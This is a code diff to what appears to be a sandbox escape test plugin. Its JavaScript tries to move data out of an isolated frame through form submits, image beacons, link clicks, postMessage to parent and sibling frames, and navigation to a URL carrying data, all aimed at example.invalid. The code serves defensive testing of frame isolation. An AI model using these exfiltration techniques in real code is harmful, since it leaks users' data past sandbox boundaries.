@@ -38,13 +38,13 @@ export default {
           await attempt("formSubmit", () => { const f = document.createElement("form"); f.action = "https://example.invalid/form"; f.method = "post"; f.target = "_blank"; const i = document.createElement("input"); i.name = "d"; i.value = "secret"; f.append(i); document.body.append(f); f.submit(); return "submitted"; });
           await attempt("imageBeacon", () => { const i = new Image(); i.src = "https://example.invalid/pixel.png?d=1"; return "set"; });
           await attempt("linkClick", () => { const a = document.createElement("a"); a.href = "https://example.invalid/link"; a.target = "_blank"; document.body.append(a); a.click(); return "clicked"; });
-          await attempt("nestedFrame", () => { const f = document.createElement("iframe"); document.body.append(f); return f.contentWindow === null ? "null" : "GOT-WINDOW"; });
           await attempt("postMessageParent", () => { window.parent.postMessage({ v: 1, t: "init" }, "*"); window.parent.postMessage({ v: 1, t: "exported", seq: 1, id: 1, kind: "png" }, "*"); return "posted"; });
           await attempt("hijackSibling", () => { const mc = new MessageChannel(); for (let i = 0; i < window.parent.frames.length; i++) { try { window.parent.frames[i].postMessage({ v: 1, t: "init" }, "*", [new MessageChannel().port2]); } catch { /* blocked */ } } return "tried"; });
           await attempt("clipboard", () => typeof navigator.clipboard);
           pre.textContent = JSON.stringify(out);
           pre.setAttribute("data-done", "1");
           // last: navigate the frame itself to a URL that would carry data out in its query string; the shell's frame-src must refuse it (R42-02)
+          setTimeout(() => { try { document.body.append(document.createElement("iframe")); } catch { /* R49-07: a nested frame gets the frame stopped */ } }, 1500);
           setTimeout(() => { try { location.href = "https://example.invalid/self?d=" + encodeURIComponent(JSON.stringify(props.input.frames)); } catch { /* blocked */ } }, 2500);
         })();
         return { update() {}, resize() {}, export: async () => new Blob([""]), focus() {}, destroy() { pre.remove(); } };
